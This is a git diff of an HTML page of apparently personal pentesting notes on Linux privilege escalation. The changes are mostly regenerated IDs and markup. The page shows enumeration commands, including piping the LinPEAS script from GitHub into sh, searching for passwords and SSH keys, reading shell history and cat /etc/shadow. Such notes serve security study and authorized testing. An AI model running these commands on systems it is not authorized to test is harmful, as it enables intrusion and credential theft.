@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:48 -->
+<!-- 2026-12-01 Tue 21:32 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Linux Privilege Escalation</title>
@@ -868,34 +868,34 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgaacd235">1. Automated Enumeration</a></li>
-<li><a href="#org5b0071b">2. Manual Enumeration Checklist</a>
+<li><a href="#org7b58003">1. Automated Enumeration</a></li>
+<li><a href="#orge61f9f3">2. Manual Enumeration Checklist</a>
 <ul>
-<li><a href="#org9766666">System and Kernel</a></li>
-<li><a href="#org0194f90">Current User Context</a></li>
-<li><a href="#orga8875b1">SUID / SGID Binaries</a></li>
-<li><a href="#orgcd4f1ae">Capabilities</a></li>
-<li><a href="#org853375e">Writable Files and Directories</a></li>
-<li><a href="#org7ed97c3">Cron Jobs</a></li>
-<li><a href="#org39b6d06">Interesting Files</a></li>
-<li><a href="#org81f387e">Network and Services</a></li>
-<li><a href="#orga13c176">NFS</a></li>
+<li><a href="#orge753a47">System and Kernel</a></li>
+<li><a href="#org16c5520">Current User Context</a></li>
+<li><a href="#org045bd4c">SUID / SGID Binaries</a></li>
+<li><a href="#org6f5f939">Capabilities</a></li>
+<li><a href="#org988ceb6">Writable Files and Directories</a></li>
+<li><a href="#org8aaf371">Cron Jobs</a></li>
+<li><a href="#org322a66b">Interesting Files</a></li>
+<li><a href="#org344d926">Network and Services</a></li>
+<li><a href="#orgffe7589">NFS</a></li>
 </ul>
 </li>
-<li><a href="#org8eeac92">3. Exploitation Vectors</a>
+<li><a href="#orgad62474">3. Exploitation Vectors</a>
 <ul>
-<li><a href="#org5937293">Sudo Abuse</a></li>
-<li><a href="#org43545b2">SUID Binary Abuse</a></li>
-<li><a href="#orge64de45">Capabilities Abuse</a></li>
-<li><a href="#org6a642d4">Writable /etc/passwd</a></li>
-<li><a href="#org22495c3">Cron Job Abuse</a></li>
-<li><a href="#org004accb">Path Hijacking</a></li>
-<li><a href="#orgc223bc2">Kernel Exploits</a></li>
-<li><a href="#orgf4c0e15">NFS no<sub>root</sub><sub>squash</sub></a></li>
+<li><a href="#orgbfce672">Sudo Abuse</a></li>
+<li><a href="#org75c5203">SUID Binary Abuse</a></li>
+<li><a href="#orgadd62da">Capabilities Abuse</a></li>
+<li><a href="#orgbb054d8">Writable /etc/passwd</a></li>
+<li><a href="#orgefa471f">Cron Job Abuse</a></li>
+<li><a href="#orgc701792">Path Hijacking</a></li>
+<li><a href="#org5afb251">Kernel Exploits</a></li>
+<li><a href="#orgc720a17">NFS no<sub>root</sub><sub>squash</sub></a></li>
 </ul>
 </li>
-<li><a href="#org24ad65f">4. Quick Wins to Check First</a></li>
-<li><a href="#orgb82dc67">Tips</a></li>
+<li><a href="#org5dc2ea7">4. Quick Wins to Check First</a></li>
+<li><a href="#orge249cf8">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -915,23 +915,23 @@ Related: <a href="20260314T005719--linux-smart-enumeration__cybersecurity_tool.h
          <a href="20260206T060723--persistence__concept_cybersecurity.html">Persistence</a>
          <a href="20260802T210000--dangerous-group-membership-privilege-escalation__cybersecurity_pentesting_technique.html">Dangerous Group Membership Privilege Escalation</a>
 </p>
-<div id="outline-container-orgaacd235" class="outline-2">
-<h2 id="orgaacd235">1. Automated Enumeration</h2>
-<div class="outline-text-2" id="text-orgaacd235">
+<div id="outline-container-org7b58003" class="outline-2">
+<h2 id="org7b58003">1. Automated Enumeration</h2>
+<div class="outline-text-2" id="text-org7b58003">
 <p>
 Run these first. Review output before doing anything manually.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c3d5aa9c4a5d47ada4718fd11b70740b>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a2a642726b1847ff908b28f9c224010f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c3d5aa9c4a5d47ada4718fd11b70740b=document.querySelector('button[name=btn_c3d5aa9c4a5d47ada4718fd11b70740b]');
-copyBtnbtn_c3d5aa9c4a5d47ada4718fd11b70740b.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# LinPEAS — most comprehensive\ncurl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh\n# or transfer and run\nchmod +x linpeas.sh && ./linpeas.sh | tee linpeas.out\n\n# Linux Smart Enumeration — cleaner output, tiered verbosity\n./lse.sh -l 1      # basic\n./lse.sh -l 2      # full\n`);copyBtnbtn_c3d5aa9c4a5d47ada4718fd11b70740b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c3d5aa9c4a5d47ada4718fd11b70740b.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a2a642726b1847ff908b28f9c224010f=document.querySelector('button[name=btn_a2a642726b1847ff908b28f9c224010f]');
+copyBtnbtn_a2a642726b1847ff908b28f9c224010f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# LinPEAS — most comprehensive\ncurl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh\n# or transfer and run\nchmod +x linpeas.sh && ./linpeas.sh | tee linpeas.out\n\n# Linux Smart Enumeration — cleaner output, tiered verbosity\n./lse.sh -l 1      # basic\n./lse.sh -l 2      # full\n`);copyBtnbtn_a2a642726b1847ff908b28f9c224010f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a2a642726b1847ff908b28f9c224010f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">LinPEAS &#8212; most comprehensive
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">LinPEAS &#8212; most comprehensive
 </span>curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">or transfer and run
 </span>chmod +x linpeas.sh &amp;&amp; ./linpeas.sh | tee linpeas.out
@@ -939,152 +939,152 @@ let res = copyTextToClipboard(`# LinPEAS — most comprehensive\ncurl -L https:/
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Linux Smart Enumeration &#8212; cleaner output, tiered verbosity
 </span>./lse.sh -l 1      <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">basic
 </span>./lse.sh -l 2      <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">full</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org5b0071b" class="outline-2">
-<h2 id="org5b0071b">2. Manual Enumeration Checklist</h2>
-<div class="outline-text-2" id="text-org5b0071b">
+<div id="outline-container-orge61f9f3" class="outline-2">
+<h2 id="orge61f9f3">2. Manual Enumeration Checklist</h2>
+<div class="outline-text-2" id="text-orge61f9f3">
 </div>
-<div id="outline-container-org9766666" class="outline-3">
-<h3 id="org9766666">System and Kernel</h3>
-<div class="outline-text-3" id="text-org9766666">
+<div id="outline-container-orge753a47" class="outline-3">
+<h3 id="orge753a47">System and Kernel</h3>
+<div class="outline-text-3" id="text-orge753a47">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_48b238c186874b7aa26c025105c503e9>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ebc15b45d40a4f07ba24395249bd49e8>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_48b238c186874b7aa26c025105c503e9=document.querySelector('button[name=btn_48b238c186874b7aa26c025105c503e9]');
-copyBtnbtn_48b238c186874b7aa26c025105c503e9.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`uname -a                          # kernel version — check for exploits\ncat /etc/os-release               # distro and version\ncat /proc/version\n`);copyBtnbtn_48b238c186874b7aa26c025105c503e9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_48b238c186874b7aa26c025105c503e9.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ebc15b45d40a4f07ba24395249bd49e8=document.querySelector('button[name=btn_ebc15b45d40a4f07ba24395249bd49e8]');
+copyBtnbtn_ebc15b45d40a4f07ba24395249bd49e8.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`uname -a                          # kernel version — check for exploits\ncat /etc/os-release               # distro and version\ncat /proc/version\n`);copyBtnbtn_ebc15b45d40a4f07ba24395249bd49e8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ebc15b45d40a4f07ba24395249bd49e8.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">uname -a                          <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">kernel version &#8212; check for exploits
+<pre class="src src-shell"><code>uname -a                          <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">kernel version &#8212; check for exploits
 </span>cat /etc/os-release               <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">distro and version
 </span>cat /proc/version
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org0194f90" class="outline-3">
-<h3 id="org0194f90">Current User Context</h3>
-<div class="outline-text-3" id="text-org0194f90">
+<div id="outline-container-org16c5520" class="outline-3">
+<h3 id="org16c5520">Current User Context</h3>
+<div class="outline-text-3" id="text-org16c5520">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_fa1fe164460741709738de43fb635756>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1c56b47bc5ba42bda35422874c820955>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_fa1fe164460741709738de43fb635756=document.querySelector('button[name=btn_fa1fe164460741709738de43fb635756]');
-copyBtnbtn_fa1fe164460741709738de43fb635756.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`id                                # uid, gid, groups\nwhoami\ngroups                            # cross-check against dangerous groups\n                                  # (disk, docker, lxd, adm) — see\n                                  # [[file:20260802T210000--dangerous-group-membership-privilege-escalation__cybersecurity_pentesting_technique.org][Dangerous Group Membership Privilege Escalation]]\nsudo -l                           # what can this user run as root?\ncat /etc/sudoers 2>/dev/null\n`);copyBtnbtn_fa1fe164460741709738de43fb635756.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_fa1fe164460741709738de43fb635756.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_1c56b47bc5ba42bda35422874c820955=document.querySelector('button[name=btn_1c56b47bc5ba42bda35422874c820955]');
+copyBtnbtn_1c56b47bc5ba42bda35422874c820955.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`id                                # uid, gid, groups\nwhoami\ngroups                            # cross-check against dangerous groups\n                                  # (disk, docker, lxd, adm) — see\n                                  # [[file:20260802T210000--dangerous-group-membership-privilege-escalation__cybersecurity_pentesting_technique.org][Dangerous Group Membership Privilege Escalation]]\nsudo -l                           # what can this user run as root?\ncat /etc/sudoers 2>/dev/null\n`);copyBtnbtn_1c56b47bc5ba42bda35422874c820955.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1c56b47bc5ba42bda35422874c820955.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">id                                <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">uid, gid, groups
+<pre class="src src-shell"><code>id                                <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">uid, gid, groups
 </span>whoami
 groups                            <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">cross-check against dangerous groups
 </span>                                  <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">(disk, docker, lxd, adm) &#8212; see
 </span>                                  <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">[[file:20260802T210000--dangerous-group-membership-privilege-escalation__cybersecurity_pentesting_technique.org][Dangerous Group Membership Privilege Escalation]]
 </span>sudo -l                           <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">what can this user run as root?
 </span>cat /etc/sudoers 2&gt;/dev/null
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orga8875b1" class="outline-3">
-<h3 id="orga8875b1">SUID / SGID Binaries</h3>
-<div class="outline-text-3" id="text-orga8875b1">
+<div id="outline-container-org045bd4c" class="outline-3">
+<h3 id="org045bd4c">SUID / SGID Binaries</h3>
+<div class="outline-text-3" id="text-org045bd4c">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_94860342206542cba5c5e872b1e55f17>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1c71f76cb40148d3af43a84d0de99ba7>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_94860342206542cba5c5e872b1e55f17=document.querySelector('button[name=btn_94860342206542cba5c5e872b1e55f17]');
-copyBtnbtn_94860342206542cba5c5e872b1e55f17.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`find / -perm -4000 -type f 2>/dev/null    # SUID\nfind / -perm -2000 -type f 2>/dev/null    # SGID\n`);copyBtnbtn_94860342206542cba5c5e872b1e55f17.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_94860342206542cba5c5e872b1e55f17.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_1c71f76cb40148d3af43a84d0de99ba7=document.querySelector('button[name=btn_1c71f76cb40148d3af43a84d0de99ba7]');
+copyBtnbtn_1c71f76cb40148d3af43a84d0de99ba7.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`find / -perm -4000 -type f 2>/dev/null    # SUID\nfind / -perm -2000 -type f 2>/dev/null    # SGID\n`);copyBtnbtn_1c71f76cb40148d3af43a84d0de99ba7.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1c71f76cb40148d3af43a84d0de99ba7.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">find / -perm -4000 -type f 2&gt;/dev/null    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">SUID
+<pre class="src src-shell"><code>find / -perm -4000 -type f 2&gt;/dev/null    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">SUID
 </span>find / -perm -2000 -type f 2&gt;/dev/null    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">SGID</span>
-</pre>
+</code></pre>
 </div></div>
 <p>
 Cross-reference results against <a href="20260314T005728--gtfobins__cybersecurity_tool.html">GTFOBins</a>.
 </p>
 </div>
 </div>
-<div id="outline-container-orgcd4f1ae" class="outline-3">
-<h3 id="orgcd4f1ae">Capabilities</h3>
-<div class="outline-text-3" id="text-orgcd4f1ae">
+<div id="outline-container-org6f5f939" class="outline-3">
+<h3 id="org6f5f939">Capabilities</h3>
+<div class="outline-text-3" id="text-org6f5f939">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_20d8cddb29e14e60b6dbf502208adb12>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_724b3713ce1d49b19ecf5603af312c71>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_20d8cddb29e14e60b6dbf502208adb12=document.querySelector('button[name=btn_20d8cddb29e14e60b6dbf502208adb12]');
-copyBtnbtn_20d8cddb29e14e60b6dbf502208adb12.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`getcap -r / 2>/dev/null\n# cap_setuid+ep on python/perl/ruby → trivial root\n`);copyBtnbtn_20d8cddb29e14e60b6dbf502208adb12.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_20d8cddb29e14e60b6dbf502208adb12.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_724b3713ce1d49b19ecf5603af312c71=document.querySelector('button[name=btn_724b3713ce1d49b19ecf5603af312c71]');
+copyBtnbtn_724b3713ce1d49b19ecf5603af312c71.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`getcap -r / 2>/dev/null\n# cap_setuid+ep on python/perl/ruby → trivial root\n`);copyBtnbtn_724b3713ce1d49b19ecf5603af312c71.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_724b3713ce1d49b19ecf5603af312c71.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">getcap -r / 2&gt;/dev/null
+<pre class="src src-shell"><code>getcap -r / 2&gt;/dev/null
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">cap_setuid+ep on python/perl/ruby &#8594; trivial root</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org853375e" class="outline-3">
-<h3 id="org853375e">Writable Files and Directories</h3>
-<div class="outline-text-3" id="text-org853375e">
+<div id="outline-container-org988ceb6" class="outline-3">
+<h3 id="org988ceb6">Writable Files and Directories</h3>
+<div class="outline-text-3" id="text-org988ceb6">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f05dafe29d514efe86dd8215a16c24ce>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ba86b3b3f2de461783a2e81d3693ee57>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f05dafe29d514efe86dd8215a16c24ce=document.querySelector('button[name=btn_f05dafe29d514efe86dd8215a16c24ce]');
-copyBtnbtn_f05dafe29d514efe86dd8215a16c24ce.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# World-writable files\nfind / -writable -type f 2>/dev/null | grep -v proc\n\n# Writable directories in PATH\necho $PATH | tr ':' '\\n' | xargs -I{} find {} -writable 2>/dev/null\n`);copyBtnbtn_f05dafe29d514efe86dd8215a16c24ce.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f05dafe29d514efe86dd8215a16c24ce.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ba86b3b3f2de461783a2e81d3693ee57=document.querySelector('button[name=btn_ba86b3b3f2de461783a2e81d3693ee57]');
+copyBtnbtn_ba86b3b3f2de461783a2e81d3693ee57.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# World-writable files\nfind / -writable -type f 2>/dev/null | grep -v proc\n\n# Writable directories in PATH\necho $PATH | tr ':' '\\n' | xargs -I{} find {} -writable 2>/dev/null\n`);copyBtnbtn_ba86b3b3f2de461783a2e81d3693ee57.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ba86b3b3f2de461783a2e81d3693ee57.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">World-writable files
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">World-writable files
 </span>find / -writable -type f 2&gt;/dev/null | grep -v proc
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Writable directories in PATH
 </span><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">PATH</span> | tr <span style="color: var(--clr-string); background-color: var(--bg-string);">':'</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'\n'</span> | xargs -I{} find {} -writable 2&gt;/dev/null
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org7ed97c3" class="outline-3">
-<h3 id="org7ed97c3">Cron Jobs</h3>
-<div class="outline-text-3" id="text-org7ed97c3">
+<div id="outline-container-org8aaf371" class="outline-3">
+<h3 id="org8aaf371">Cron Jobs</h3>
+<div class="outline-text-3" id="text-org8aaf371">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_da93890ead924f5a9e42b94c9725681c>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_086ddc71189a4a50bf40ff6f0c9aedda>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_da93890ead924f5a9e42b94c9725681c=document.querySelector('button[name=btn_da93890ead924f5a9e42b94c9725681c]');
-copyBtnbtn_da93890ead924f5a9e42b94c9725681c.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`cat /etc/crontab\nls -la /etc/cron*\ncrontab -l\n# Watch for running processes — catch cron jobs in flight\nwatch -n 1 ps aux\n# Or use pspy (no root needed)\n./pspy64\n`);copyBtnbtn_da93890ead924f5a9e42b94c9725681c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_da93890ead924f5a9e42b94c9725681c.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_086ddc71189a4a50bf40ff6f0c9aedda=document.querySelector('button[name=btn_086ddc71189a4a50bf40ff6f0c9aedda]');
+copyBtnbtn_086ddc71189a4a50bf40ff6f0c9aedda.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`cat /etc/crontab\nls -la /etc/cron*\ncrontab -l\n# Watch for running processes — catch cron jobs in flight\nwatch -n 1 ps aux\n# Or use pspy (no root needed)\n./pspy64\n`);copyBtnbtn_086ddc71189a4a50bf40ff6f0c9aedda.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_086ddc71189a4a50bf40ff6f0c9aedda.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">cat /etc/crontab
+<pre class="src src-shell"><code>cat /etc/crontab
 ls -la /etc/cron*
 crontab -l
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Watch for running processes &#8212; catch cron jobs in flight
 </span>watch -n 1 ps aux
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Or use pspy (no root needed)
 </span>./pspy64
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org39b6d06" class="outline-3">
-<h3 id="org39b6d06">Interesting Files</h3>
-<div class="outline-text-3" id="text-org39b6d06">
+<div id="outline-container-org322a66b" class="outline-3">
+<h3 id="org322a66b">Interesting Files</h3>
+<div class="outline-text-3" id="text-org322a66b">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_feb3705bfdc9497381b4c93771d34879>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_db337e08b53b425aba1d2bef2965ba97>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_feb3705bfdc9497381b4c93771d34879=document.querySelector('button[name=btn_feb3705bfdc9497381b4c93771d34879]');
-copyBtnbtn_feb3705bfdc9497381b4c93771d34879.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Config files with credentials\ngrep -r \"password\\|passwd\\|secret\\|key\" /var/www /opt /home 2>/dev/null\n\n# SSH keys\nfind / -name \"id_rsa\" -o -name \"id_ecdsa\" 2>/dev/null\ncat ~/.ssh/authorized_keys\n\n# History files\ncat ~/.bash_history\ncat ~/.zsh_history\n\n# Shadow file (readable = game over)\ncat /etc/shadow 2>/dev/null\n`);copyBtnbtn_feb3705bfdc9497381b4c93771d34879.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_feb3705bfdc9497381b4c93771d34879.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_db337e08b53b425aba1d2bef2965ba97=document.querySelector('button[name=btn_db337e08b53b425aba1d2bef2965ba97]');
+copyBtnbtn_db337e08b53b425aba1d2bef2965ba97.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Config files with credentials\ngrep -r \"password\\|passwd\\|secret\\|key\" /var/www /opt /home 2>/dev/null\n\n# SSH keys\nfind / -name \"id_rsa\" -o -name \"id_ecdsa\" 2>/dev/null\ncat ~/.ssh/authorized_keys\n\n# History files\ncat ~/.bash_history\ncat ~/.zsh_history\n\n# Shadow file (readable = game over)\ncat /etc/shadow 2>/dev/null\n`);copyBtnbtn_db337e08b53b425aba1d2bef2965ba97.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_db337e08b53b425aba1d2bef2965ba97.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Config files with credentials
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Config files with credentials
 </span>grep -r <span style="color: var(--clr-string); background-color: var(--bg-string);">"password\|passwd\|secret\|key"</span> /var/www /opt /home 2&gt;/dev/null
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">SSH keys
@@ -1097,73 +1097,73 @@ cat ~/.zsh_history
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Shadow file (readable = game over)
 </span>cat /etc/shadow 2&gt;/dev/null
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org81f387e" class="outline-3">
-<h3 id="org81f387e">Network and Services</h3>
-<div class="outline-text-3" id="text-org81f387e">
+<div id="outline-container-org344d926" class="outline-3">
+<h3 id="org344d926">Network and Services</h3>
+<div class="outline-text-3" id="text-org344d926">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8dfdbc29bcf3466d874078b3ef939848>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_58f8a38d31f24e4caa1834669029cfda>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8dfdbc29bcf3466d874078b3ef939848=document.querySelector('button[name=btn_8dfdbc29bcf3466d874078b3ef939848]');
-copyBtnbtn_8dfdbc29bcf3466d874078b3ef939848.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`ss -tlnp                          # listening ports\nnetstat -tlnp 2>/dev/null\ncat /etc/hosts\n`);copyBtnbtn_8dfdbc29bcf3466d874078b3ef939848.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8dfdbc29bcf3466d874078b3ef939848.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_58f8a38d31f24e4caa1834669029cfda=document.querySelector('button[name=btn_58f8a38d31f24e4caa1834669029cfda]');
+copyBtnbtn_58f8a38d31f24e4caa1834669029cfda.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`ss -tlnp                          # listening ports\nnetstat -tlnp 2>/dev/null\ncat /etc/hosts\n`);copyBtnbtn_58f8a38d31f24e4caa1834669029cfda.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_58f8a38d31f24e4caa1834669029cfda.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
